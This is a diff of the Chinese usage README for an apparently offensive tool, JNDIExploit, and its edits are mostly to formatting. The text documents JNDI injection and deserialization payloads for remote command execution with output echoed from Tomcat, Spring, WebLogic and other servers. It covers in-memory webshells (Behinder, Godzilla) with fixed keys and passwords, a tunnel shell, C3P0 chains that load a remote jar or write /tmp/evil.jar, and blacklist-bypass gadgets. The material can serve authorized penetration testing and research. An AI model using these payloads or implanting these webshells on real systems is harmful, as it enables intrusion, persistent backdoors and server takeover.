@@ -1,8 +1,8 @@
-# 😈使用说明
+# 使用说明
 
 ```所有使用示例，用的是Yakit的FUZZ语法```
 
-使用 ```java -jar JNDIExploit-[version].jar -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
+使用 ```java -jar JNDIExploit-[version].jar --jndi -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
 ```
 Usage: java -jar JNDIExploit-[version].jar --jndi [options]
@@ -23,26 +23,26 @@ java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 ```
 
 * 目前支持的所有 ```PayloadType``` 为
-    * ```Bypass```: 用于rmi本地工厂类加载，通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```TomcatEcho```: 用于在中间件为 ```Tomcat``` 时命令执行结果的回显，通过添加自定义```header``` ```cmd: whoami```
-      的方式传递想要执行的命令
-    * ```SpringEcho```: 用于在框架为 ```SpringMVC/SpringBoot```
-      时命令执行结果的回显，通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```JbossEcho```: Jboss 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```WeblogicEcho```: weblogic 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```WebsphereEcho```: websphere 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```ResinEcho```: Resin 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```JettyEcho```: Jetty7,8,9版本命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```WindowsEcho```: Windows 命令执行回显, 只执行了whoami
-    * ```Struts2Echo```: Struts2 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```LinuxEcho1```: Linux 命令执行回显, 只执行了id，
-        + 原理是遍历当前进程 fd 目录下的所有和 socket 相关的 fd 文件，并输出结果;
-        + 缺陷：1. 会影响同一时间点所有访问网站的用户（也会看到自定义回显的结果）; 2. 在8次左右有可能导致应用崩溃
-    * ```LinuxEcho2```: Linux 命令执行回显, 只执行了id
-        + 原理：通过延迟等方法来确定唯一正确的 fd 文件;
-        + 不会影响访问网站的其他用户，也不会导致应用崩溃;
-    * ```AllEcho```: 自动选择命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
-    * ```qi4l```：用于执行命令，如果命令有特殊字符，支持对命令进行 Base64编码后传输
+  * ```Bypass```: 用于rmi本地工厂类加载，通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```TomcatEcho```: 用于在中间件为 ```Tomcat``` 时命令执行结果的回显，通过添加自定义```header``` ```cmd: whoami```
+    的方式传递想要执行的命令
+  * ```SpringEcho```: 用于在框架为 ```SpringMVC/SpringBoot```
+    时命令执行结果的回显，通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```JbossEcho```: Jboss 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```WeblogicEcho```: weblogic 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```WebsphereEcho```: websphere 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```ResinEcho```: Resin 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```JettyEcho```: Jetty7,8,9版本命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```WindowsEcho```: Windows 命令执行回显, 只执行了whoami
+  * ```Struts2Echo```: Struts2 命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```LinuxEcho1```: Linux 命令执行回显, 只执行了id，
+    + 原理是遍历当前进程 fd 目录下的所有和 socket 相关的 fd 文件，并输出结果;
+    + 缺陷：1. 会影响同一时间点所有访问网站的用户（也会看到自定义回显的结果）; 2. 在8次左右有可能导致应用崩溃
+  * ```LinuxEcho2```: Linux 命令执行回显, 只执行了id
+    + 原理：通过延迟等方法来确定唯一正确的 fd 文件;
+    + 不会影响访问网站的其他用户，也不会导致应用崩溃;
+  * ```AllEcho```: 自动选择命令执行回显, 通过添加自定义```header``` ```cmd: whoami``` 的方式传递想要执行的命令
+  * ```qi4l```：用于执行命令，如果命令有特殊字符，支持对命令进行 Base64编码后传输
 
 + 直接命令执行示例：
 ```
@@ -77,7 +77,7 @@ java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 
 ---
 
-# 🦄内存马
+## 🦄内存马
 
 两种添加方式：
 
@@ -88,12 +88,12 @@ java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 不指定类型就默认为冰蝎马。
 
 - t 选择内存马的类型
-    - 不指定类型就默认为冰蝎马
-    - bx: 冰蝎内存马，```key: nu1ryyds```, ```Referer：https://nu1r.cn/```
-    - gz: 哥斯拉内存马，```pass: nu1r```, ```Referer：https://nu1r.cn/```
-    - gzraw: 哥斯拉 raw 类型的内存马, ```pass: nu1r```, ```Referer：https://nu1r.cn/```
-    - cmd: cmd命令回显内存马
-    - sou5: suo5 隧道马
+  - 不指定类型就默认为冰蝎马
+  - bx: 冰蝎内存马，```key: nu1ryyds```, ```Referer：https://nu1r.cn/```
+  - gz: 哥斯拉内存马，```pass: nu1r```, ```Referer：https://nu1r.cn/```
+  - gzraw: 哥斯拉 raw 类型的内存马, ```pass: nu1r```, ```Referer：https://nu1r.cn/```
+  - cmd: cmd命令回显内存马
+  - sou5: suo5 隧道马
 - a：是否继承恶意类 AbstractTranslet
 - o：使用反射绕过
 - w：Windows下使用Agent写入
@@ -141,7 +141,7 @@ java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 
 ---
 
-# 👻 BeanShell1 与 Clojure 利用链的拓展
+## 👻 BeanShell1 与 Clojure 利用链的拓展
 
 对于 `BeanShell1` 及 `Clojure` 这两个基于脚本语言解析的漏利用方式。
 
@@ -194,15 +194,15 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-# 🐗C3P04的使用
+## 🐗C3P04的使用
 
 * 远程加载 Jar 包
-    * C3P04 'remoteJar-http://1.1.1.1.com/1.jar'
+  * C3P04 'remoteJar-http://1.1.1.1.com/1.jar'
 * 向服务器写入 Jar 包并加载（不出网）
-    * C3P04 'writeJar-/tmp/evil.jar:./yaml.jar'
-    * C3P04 'localJar-./yaml.jar'
+  * C3P04 'writeJar-/tmp/evil.jar:./yaml.jar'
+  * C3P04 'localJar-./yaml.jar'
 * C3P0 二次反序列化
-    * C3P04 'c3p0Double-/usr/CC6.ser'
+  * C3P04 'c3p0Double-/usr/CC6.ser'
 
 ```
 {{url
@@ -214,7 +214,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-# 🐅SignedObject 二次反序列化 Gadget
+## 🐅SignedObject 二次反序列化 Gadget
 
 用来进行某些场景的绕过（常见如 TemplatesImpl 黑名单，CTF 中常出现的 CC 无数组加黑名单等）
 
@@ -246,7 +246,7 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 
 ---
 
-# 🕷️Deserialization路由
+## 🕷️Deserialization路由
 
 | Gadget                                      | 依赖                                                                                                                                                                                                                                                                         | ps            |
 |:--------------------------------------------|:---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|---------------|
@@ -441,7 +441,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-# 🐣其他利用链拓展
+## 🐣其他利用链拓展
 
 对于除了以上的利用链,使用的是 `TemplatesImpl` 类来实现。
 
@@ -453,7 +453,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-# 🐮任意自定义代码
+## 🐮任意自定义代码
 
 对于使用了 `TemplatesImpl` 类来实现的链子来说，可以使用此方法
 
@@ -472,7 +472,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 }}
 ```
 
-# 🦜利用链探测
+## 🦜利用链探测
 
 参考了 kezibei 师傅的 URLDNS 项目，实际情况可能有如下几种情况导致问题：
 
@@ -512,7 +512,7 @@ BC ：BCEL Classloader - 通过 ..bcel...ClassLoader.loadClass().newInstance() �
 | linux<br />windows                          | winlinux                | sun.awt.X11.AwtGraphicsConfigData<br />sun.awt.windows.WButtonPeer                                                                                                                | windows/linux版本判断                                                                  |
 |                                             | all                     |                                                                                                                                                                                   | 全部检测                                                                               |
 
-# 🐳自定义
+## 🐳自定义
 
 + 自定义链子
 
